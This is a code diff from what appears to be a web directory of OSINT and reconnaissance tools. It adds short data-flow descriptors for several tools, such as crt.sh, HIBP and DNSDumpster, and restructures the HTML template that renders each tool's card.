+ crtsh:[{k:"seed",n:"%.domain"},{k:"src",g:["CT logs"]},{k:"proc",n:"parse certs"},{k:"out",n:"Subdomains"}],
+ hibp:[{k:"seed",n:"email / domain"},{k:"src",g:["breach corpus"]},{k:"proc",n:"match"},{k:"out",n:"Exposed accounts"}],
+ dnsdumpster:[{k:"seed",n:"domain"},{k:"src",g:["passive DNS"]},{k:"proc",n:"map records"},{k:"out",n:"Subs · MX · hosts"}],
+ dnschecker:[{k:"seed",n:"domain"},{k:"proc",n:"global resolvers"},{k:"filter",n:"A · CNAME · MX"},{k:"out",n:"Records · anomalies"}],
+ pdtm:[{k:"seed",n:"domain"},{k:"proc",n:"subfinder \u2192 httpx",s:"\u2192 nuclei"},{k:"filter",n:"live hosts"},{k:"out",n:"Findings"}],
  theharvester:[{k:"seed",n:"example.com"},{k:"src",g:["Search engines","CT logs","DNS","Shodan / APIs"]},{k:"proc",n:"theHarvester",s:"aggregate"},{k:"out",n:"Emails · hosts · IPs"}],
  spiderfoot:[{k:"seed",n:"domain / email"},{k:"src",g:["200+ modules","CT · DNS · WHOIS","breach feeds"]},{k:"proc",n:"correlate"},{k:"out",n:"Graph · breaches"}],
  "recon-ng":[{k:"seed",n:"domain"},{k:"src",g:["marketplace","modules"]},{k:"proc",n:"workspace DB"},{k:"out",n:"Hosts · contacts"}],
@@ -1183,14 +2004,15 @@ function card(t){
   const del=t._community?`<button class="del" type="button" data-doc="${esc(t._docId)}" data-tid="${esc(t._toolId)}">${t._editedBuiltin?'revert':'remove'}</button>`:'';
   return `<article class="card" id="${esc(t.id)}" data-cat="${t.cat}" data-comm="${(t._community&&!t._editedBuiltin)?1:0}" data-blob="${esc((t.name+' '+t.tag+' '+t.what+' '+t.sub).toLowerCase())}">
     <div class="chead">
-      <span class="nm">${esc(t.name)}</span>
-      <span class="badge ${cm[1]}">${cm[0]}</span>
-      ${comm}${aidr}
-      <span class="badge ${arch?'b-arch':''}" style="${arch?'':'display:none'}">Archived</span>
-      <span class="sub-t">${esc(t.sub)}${auth}</span>
-      <span class="tag">${esc(t.tag)}</span>
-      ${edit}${del}
-      <span class="ar">&#9656;</span>
+      <div class="chead-main">
+        <span class="nm">${esc(t.name)}</span>
+        <span class="badge ${cm[1]}">${cm[0]}</span>
+        ${comm}${aidr}
+        <span class="badge ${arch?'b-arch':''}" style="${arch?'':'display:none'}">Archived</span>
+        <span class="sub-t">${esc(t.sub)}${auth}</span>
+        <span class="tag">${esc(t.tag)}</span>
+      </div>
+      <span class="cact">${edit}${del}<span class="ar">&#9656;</span></span>
     </div>${body}
   </article>`;
 }
